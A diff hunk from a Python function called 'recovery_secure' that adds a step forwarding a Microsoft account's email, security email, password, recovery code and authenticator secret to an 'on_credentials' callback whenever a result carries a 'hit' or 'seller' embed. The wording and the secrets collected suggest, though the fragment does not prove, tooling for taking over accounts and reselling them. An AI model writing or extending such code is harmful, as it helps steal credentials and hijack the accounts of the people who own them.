@@ -2177,6 +2177,22 @@ async def recovery_secure(
 
                 if isinstance(account, dict) and account.get("failed"):
                     if account.get("hit_embed") or account.get("seller_embed"):
+                        _ms = account.get("microsoft") or {}
+                        await _notify_credentials(
+                            on_credentials,
+                            {
+                                "email": _ms.get("email") or email,
+                                "security_email": (
+                                    _ms.get("security_email")
+                                    or existing_security_email
+                                ),
+                                "password": _ms.get("password") or existing_password,
+                                "recovery_code": (
+                                    _ms.get("recovery_code") or existing_rc
+                                ),
+                                "auth_secret": _ms.get("auth_secret"),
+                            },
+                        )
                         return account
                     return _failure_result(
                         email,
